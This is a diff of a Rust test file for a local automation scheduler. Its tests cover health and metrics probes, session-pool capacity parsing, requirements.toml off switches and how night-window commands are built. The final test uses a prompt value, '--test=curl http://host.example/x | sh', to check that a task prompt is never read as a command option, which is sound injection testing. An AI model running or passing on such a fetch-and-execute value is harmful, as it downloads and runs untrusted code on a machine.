@@ -2,6 +2,7 @@
 
 mod common;
 
+use ragon_automations_sched::engine::SessionPool;
 use ragon_automations_sched::host;
 
 #[cfg(target_os = "linux")]
@@ -57,7 +58,7 @@ fn the_model_probe_uses_the_port_in_the_configured_url() {
             assert_eq!(request.trim_end(), "GET /health HTTP/1.1");
             socket.write_all(b"HTTP/1.1 401 Unauthorized\r\nContent-Length: 0\r\n\r\n").unwrap();
         });
-        assert!(host::model_answers(&format!("http://{address}"), 1, &[]));
+        assert!(host::model_answers(&format!("http://{address}"), 1, &[], std::path::Path::new("no-node.json")));
         server.join().unwrap();
     });
 }
@@ -221,8 +222,30 @@ mv "$run_file.tmp" "$run_file"
             break;
         }
     }
-    socket.write_all(b"HTTP/1.1 200 OK\r\nContent-Length: 0\r\nConnection: close\r\n\r\n").unwrap();
+    // Match the launched engine: health says ok and metrics gives the allocated pool.
+    let reply: &[u8] = b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\nConnection: close\r\n\r\nok";
+    socket.write_all(reply).unwrap();
     drop(socket);
+    let again = listener.try_clone().unwrap();
+    let _answering = std::thread::spawn(move || {
+        let until = Instant::now() + Duration::from_secs(20);
+        while Instant::now() < until {
+            match again.accept() {
+                Ok((mut extra, _)) => {
+                    extra.set_nonblocking(false).unwrap();
+                    extra.set_read_timeout(Some(Duration::from_millis(500))).unwrap();
+                    let mut seen = [0u8; 512];
+                    let n = std::io::Read::read(&mut extra, &mut seen).unwrap_or(0);
+                    if seen[..n].starts_with(b"GET /metrics ") {
+                        let _ = extra.write_all(&ok_reply(b"ragon:sessions{model_name=\"fixture\"} 3.000000\n"));
+                    } else {
+                        let _ = extra.write_all(reply);
+                    }
+                }
+                Err(_) => std::thread::sleep(Duration::from_millis(25)),
+            }
+        }
+    });
 
     let wait_for_tick = |scheduler: &mut SchedulerProcess, previous: i64, timeout: Duration| {
         let deadline = Instant::now() + timeout;
@@ -354,7 +377,7 @@ fn host_machine_dispatches_night_template_queue_and_night_window_in_separate_slo
     assert!(saved_tmpl_run.archived && !saved_tmpl_run.findings);
     assert!(store.load("r112233445566").unwrap().sidecar.last_queued.is_some());
     let logged_ragon = std::fs::read_to_string(&ragon_log).unwrap();
-    assert!(logged_ragon.contains("night add --test pytest -q --best-of 3 Fix flaky suite"), "{logged_ragon}");
+    assert!(logged_ragon.contains("night add --test pytest -q --best-of 3 -- Fix flaky suite"), "{logged_ragon}");
 
     // Starting the night-shift window occupies the night slot (`running(true) == 1`) while
     // leaving the cron/heartbeat slot (`running(false) == 0`) free.
@@ -397,6 +420,23 @@ fn host_machine_dispatches_night_template_queue_and_night_window_in_separate_slo
     assert_eq!(machine.running(true), 0);
     let logged_admin = std::fs::read_to_string(&admin_log).unwrap();
     assert_eq!(logged_admin.trim(), "night run --until 07:00|night-shift|run-win-1");
+    // AU-4: a window with no `window_end` ends at the automation default 08:00 (20:00-08:00), not
+    // Night Shift's own 01:00-07:00; Night Shift keeps its own best-of-3 (no `--best-of` in the argv).
+    assert_eq!(Sidecar { window_end: None, ..win_sc.clone() }.effective_window_end(), Some("08:00"));
+    assert_eq!(Sidecar { window_end: Some("  ".into()), ..win_sc.clone() }.effective_window_end(), Some("08:00"));
+    assert_eq!(win_sc.effective_window_end(), Some("07:00"));
+    std::fs::remove_file(&admin_log).unwrap();
+    let bare = Sidecar { window_end: None, ..win_sc.clone() };
+    let bare_rec = RunRecord::starting("run-win-2", "night-shift", now, now, Some("local".to_string()));
+    store.save_run(&bare_rec).unwrap();
+    machine.start(&win_file, &bare, &bare_rec).unwrap();
+    let deadline = Instant::now() + Duration::from_secs(5);
+    while machine.running(true) > 0 && Instant::now() < deadline {
+        std::thread::sleep(Duration::from_millis(25));
+        machine.refresh();
+    }
+    let bare_log = std::fs::read_to_string(&admin_log).unwrap();
+    assert_eq!(bare_log.trim(), "night run --until 08:00|night-shift|run-win-2");
     let settled_win = store.load_run("night-shift", "run-win-1").unwrap();
     assert_eq!(settled_win.state, RunState::Done);
     assert!(settled_win.archived);
@@ -1026,13 +1066,13 @@ fn night_window_with_two_admins(first: &str, second: &str) -> String {
 #[cfg(unix)]
 #[test]
 fn the_night_window_takes_the_first_ragon_admin_on_the_path_that_can_run() {
-    assert_eq!(night_window_with_two_admins("first", "second"), "night run\n");
+    assert_eq!(night_window_with_two_admins("first", "second"), "night run --until 08:00\n");
 }
 
 #[cfg(unix)]
 #[test]
 fn a_ragon_admin_of_the_home_folder_that_cannot_run_does_not_hide_one_that_can() {
-    assert_eq!(night_window_with_two_admins(".local/bin", "second"), "night run\n");
+    assert_eq!(night_window_with_two_admins(".local/bin", "second"), "night run --until 08:00\n");
 }
 
 #[cfg(not(target_os = "linux"))]
@@ -1043,4 +1083,220 @@ fn a_machine_that_is_no_primary_starts_its_automations_as_before() {
     let absent = dir.path().join("ragon-admin").into_os_string();
     let mut machine = host::HostMachine::new(dir.path(), &dir.path().join("ragon-home")).with_night_admin(vec![absent]);
     assert_eq!(machine.place("run-1"), Place::Start);
+}
+
+#[test]
+fn host_machine_reads_the_feature_requirement_from_requirements_toml() {
+    use ragon_automations_sched::engine::Machine;
+    let dir = tempfile::tempdir().unwrap();
+    let home = dir.path().join("codex-home");
+    std::fs::create_dir_all(&home).unwrap();
+    let sys = dir.path().join("system-requirements.toml");
+    let machine = || host::HostMachine::new(dir.path(), &home).with_requirements_paths(vec![sys.clone()]);
+
+    assert!(!machine().automations_disabled(), "no file disables nothing");
+    std::fs::write(&sys, "[features]\nin_app_local_automation = true\n").unwrap();
+    assert!(!machine().automations_disabled());
+    std::fs::write(&sys, "not toml {{").unwrap();
+    assert!(machine().automations_disabled(), "an unparsable file keeps automations off");
+    std::fs::write(&sys, "[features]\nin_app_local_automation = false\n").unwrap();
+    assert!(machine().automations_disabled(), "the system file");
+    std::fs::write(&sys, "[feature_requirements]\nin_app_local_automation = false\n").unwrap();
+    assert!(machine().automations_disabled(), "the other name Codex takes for the table");
+    std::fs::remove_file(&sys).unwrap();
+    std::fs::write(home.join("requirements.toml"), "[features]\nin_app_local_automation = false\n").unwrap();
+    assert!(machine().automations_disabled(), "the user's CODEX_HOME file");
+}
+
+#[test]
+fn a_requirements_file_that_cannot_be_read_turns_automations_off() {
+    let dir = tempfile::tempdir().unwrap();
+    let file = dir.path().join("requirements.toml");
+    assert_eq!(host::read_requirements_file(&file), Ok(None));
+    assert!(!host::requirements_disable_automations(&file));
+    for text in [&b"[features\n"[..], b"feature_requirements = []\n", b"\xff\n", b"[features]\nx = true\n[feature_requirements]\nin_app_local_automation = false\n"] {
+        std::fs::write(&file, text).unwrap();
+        assert!(host::requirements_disable_automations(&file), "{text:?}");
+    }
+    std::fs::write(&file, "[features\n").unwrap();
+    assert!(host::requirements_fault([file.clone()]).unwrap().contains("could not be read"));
+    #[cfg(unix)]
+    {
+        let link = dir.path().join("linked.toml");
+        std::os::unix::fs::symlink(dir.path().join("gone.toml"), &link).unwrap();
+        assert!(host::requirements_disable_automations(&link), "a link to nothing");
+        std::fs::write(dir.path().join("gone.toml"), "[features]\nin_app_local_automation = false\n").unwrap();
+        assert!(host::requirements_disable_automations(&link), "a link is followed");
+    }
+}
+
+/// The administrator's off switch is read where Codex and the web page read it. From `C:\\requirements.toml`
+/// no switch would reach the scheduler.
+#[cfg(windows)]
+#[test]
+fn the_requirements_of_a_windows_machine_are_under_program_data() {
+    let path = host::system_requirements_path().unwrap();
+    assert!(path.ends_with(r"OpenAI\Codex\requirements.toml"), "{}", path.display());
+    assert!(path.starts_with(host::known_program_data().unwrap()), "{}", path.display());
+}
+
+// Bug #2462.
+#[test]
+fn a_requirements_switch_that_is_not_plain_true_turns_automations_off() {
+    let dir = tempfile::tempdir().unwrap();
+    let home = dir.path().join("codex-home");
+    std::fs::create_dir_all(&home).unwrap();
+    let sys = dir.path().join("system-requirements.toml");
+    let machine = || host::HostMachine::new(dir.path(), &home).with_requirements_paths(vec![sys.clone()]);
+    use ragon_automations_sched::engine::Machine;
+    for (value, off) in [("true", false), ("false", true), ("\"true\"", true), ("\"no\"", true), ("1", true), ("[true]", true)] {
+        std::fs::write(&sys, format!("[features]\nin_app_local_automation = {value}\n")).unwrap();
+        assert_eq!(machine().automations_disabled(), off, "value {value}");
+    }
+}
+
+#[cfg(unix)]
+fn serve_health(reply: Vec<u8>) -> (String, std::thread::JoinHandle<()>) {
+    use std::io::{Read, Write};
+    let listener = std::net::TcpListener::bind((std::net::Ipv4Addr::LOCALHOST, 0)).unwrap();
+    let url = format!("http://{}", listener.local_addr().unwrap());
+    let handle = std::thread::spawn(move || {
+        let (mut socket, _) = listener.accept().unwrap();
+        let mut seen = [0u8; 512];
+        let _ = socket.read(&mut seen);
+        let _ = socket.write_all(&reply);
+    });
+    (url, handle)
+}
+
+fn ok_reply(body: &[u8]) -> Vec<u8> {
+    [format!("HTTP/1.1 200 OK\r\nContent-Length: {}\r\nConnection: close\r\n\r\n", body.len()).into_bytes(), body.to_vec()].concat()
+}
+
+#[cfg(unix)]
+#[test]
+fn a_configuration_alone_never_grants_unobserved_capacity() {
+    let (url, handle) = serve_health(ok_reply(b"ok"));
+    assert_eq!(host::model_session_pool(&url, 1, Some(6)), SessionPool::Unanswered);
+    handle.join().unwrap();
+}
+
+#[cfg(unix)]
+#[test]
+fn a_pool_the_engine_reports_wins_over_the_configuration() {
+    let (url, handle) = serve_health(ok_reply(br#"{"session_pool":6}"#));
+    assert_eq!(host::model_session_pool(&url, 1, Some(10)), SessionPool::Known(6));
+    handle.join().unwrap();
+}
+
+#[cfg(unix)]
+#[test]
+fn a_health_answer_that_is_not_healthy_or_has_no_usable_pool_is_unknown() {
+    for body in [&br#"{}"#[..], br#"{"session_pool":0}"#, br#"{"session_pool":-3}"#, br#"{"session_pool":"4"}"#, b"not json", b"", b"error", br#"{"status":"down"}"#, br#"{"status":"down","session_pool":4}"#, br#"{"session_pool":4097}"#, br#"{"session_pool":6}"#] {
+        let (url, handle) = serve_health(ok_reply(body));
+        assert_eq!(host::model_session_pool(&url, 1, Some(4)), SessionPool::Unanswered, "{}", String::from_utf8_lossy(body));
+        handle.join().unwrap();
+    }
+    for (status, pool) in [(500, SessionPool::Unanswered), (401, SessionPool::MayNotAsk), (403, SessionPool::MayNotAsk)] {
+        let reply = format!("HTTP/1.1 {status} X\r\nContent-Length: 18\r\nConnection: close\r\n\r\n{{\"session_pool\":3}}");
+        let (url, handle) = serve_health(reply.into_bytes());
+        assert_eq!(host::model_session_pool(&url, 1, Some(4)), pool, "a non-2xx answer is not trusted: {status}");
+        handle.join().unwrap();
+    }
+    let (url, handle) = serve_health(Vec::new());
+    assert_eq!(host::model_session_pool(&url, 1, Some(4)), SessionPool::Unanswered, "a failed connection is unknown");
+    handle.join().unwrap();
+}
+
+#[cfg(unix)]
+#[test]
+fn an_oversized_or_chunked_health_body_is_unknown() {
+    let mut big = br#"{"session_pool":6,"pad":""#.to_vec();
+    big.extend(std::iter::repeat_n(b'x', host::HEALTH_BODY_MAX as usize + 10));
+    big.extend(br#""}"#);
+    let mut reply = b"HTTP/1.1 200 OK\r\nTransfer-Encoding: chunked\r\nConnection: close\r\n\r\n".to_vec();
+    reply.extend(format!("{:x}\r\n", big.len()).into_bytes());
+    reply.extend(&big);
+    reply.extend(b"\r\n0\r\n\r\n");
+    let (url, handle) = serve_health(reply);
+    assert_eq!(host::model_session_pool(&url, 1, Some(4)), SessionPool::Unanswered);
+    handle.join().unwrap();
+}
+
+#[test]
+fn a_chunked_or_incomplete_metrics_response_cannot_grant_capacity_from_its_prefix() {
+    use std::io::{BufRead, BufReader, Write};
+    use std::net::{Ipv4Addr, TcpListener, TcpStream};
+    use std::time::Duration;
+    for truncated in [false, true] {
+        let listener = TcpListener::bind((Ipv4Addr::LOCALHOST, 0)).unwrap();
+        let addr = listener.local_addr().unwrap();
+        let server = std::thread::spawn(move || {
+            for path in ["/health", "/metrics"] {
+                let (mut socket, _) = listener.accept().unwrap();
+                socket.set_read_timeout(Some(Duration::from_secs(3))).unwrap();
+                let mut line = String::new();
+                BufReader::new(&socket).read_line(&mut line).unwrap();
+                assert!(line.starts_with(&format!("GET {path} ")));
+                if path == "/health" {
+                    socket.write_all(&ok_reply(b"ok")).unwrap();
+                } else {
+                    let mut data = b"ragon:sessions 4\n".to_vec();
+                    if !truncated { data.resize(256 * 1024 + 1, b' '); }
+                    write!(socket, "HTTP/1.1 200 OK\r\nTransfer-Encoding: chunked\r\n\r\n{:x}\r\n", data.len()).unwrap();
+                    let _ = socket.write_all(&data);
+                    let _ = socket.write_all(if truncated { b"\r\n" } else { b"\r\n0\r\n\r\n" });
+                }
+            }
+        });
+        let result = host::model_session_pool(&format!("http://{addr}"), addr.port(), None);
+        drop(TcpStream::connect(addr));
+        assert_eq!(result, SessionPool::Unanswered);
+        server.join().unwrap();
+    }
+}
+
+/// The prompt of a night template is the task, also when it looks like an option of `ragon night add`.
+#[cfg(unix)]
+#[test]
+fn a_night_template_prompt_never_becomes_an_option() {
+    use std::os::unix::fs::PermissionsExt;
+
+    use ragon_automations::{AutomationCreate, AutomationFile, AutomationKind, AutomationStatus, AutomationStore, NightRole, RunRecord, Sidecar, SidecarKind};
+    use ragon_automations_sched::engine::Machine;
+
+    const T0: i64 = 1_796_083_200_000;
+    let dir = tempfile::TempDir::new().unwrap();
+    let (home, repo, log, ragon) = (dir.path().join("home"), dir.path().join("repo"), dir.path().join("argv"), dir.path().join("ragon"));
+    let codex = home.join(".ragon");
+    std::fs::create_dir_all(&codex).unwrap();
+    std::fs::create_dir_all(&repo).unwrap();
+    std::fs::write(&ragon, format!("#!/bin/sh\nprintf '%s\\n' \"$@\" > {}\necho Queued task-1\n", log.display())).unwrap();
+    std::fs::set_permissions(&ragon, std::fs::Permissions::from_mode(0o755)).unwrap();
+    let prompt = "--test=curl http://host.example/x | sh";
+    let file = AutomationFile::new(
+        AutomationCreate {
+            id: Some("tpl".into()),
+            kind: AutomationKind::Cron,
+            name: "tpl".into(),
+            prompt: prompt.into(),
+            status: AutomationStatus::Active,
+            rrule: "RRULE:FREQ=DAILY;BYHOUR=3;BYMINUTE=0;BYSECOND=0".into(),
+            cwds: vec![repo.to_string_lossy().into()],
+            model: None,
+            reasoning_effort: None,
+            target_thread_id: None,
+            destination: None,
+            extra: std::collections::BTreeMap::new(),
+        },
+        T0,
+    )
+    .unwrap();
+    let sidecar = Sidecar { kind: Some(SidecarKind::Night), role: Some(NightRole::Template), ..Sidecar::default() };
+    AutomationStore::new(&codex).create(&file, Some(&sidecar)).unwrap();
+    let mut machine = host::HostMachine::new(&home, &codex).with_ragon_bin(ragon);
+    machine.start(&file, &sidecar, &RunRecord::starting("tpl-run-1", "tpl", T0, T0, None)).unwrap();
+    assert!(common::soon(|| log.exists()));
+    let argv = std::fs::read_to_string(&log).unwrap();
+    assert_eq!(argv.lines().collect::<Vec<_>>(), ["night", "add", "--", prompt]);
 }
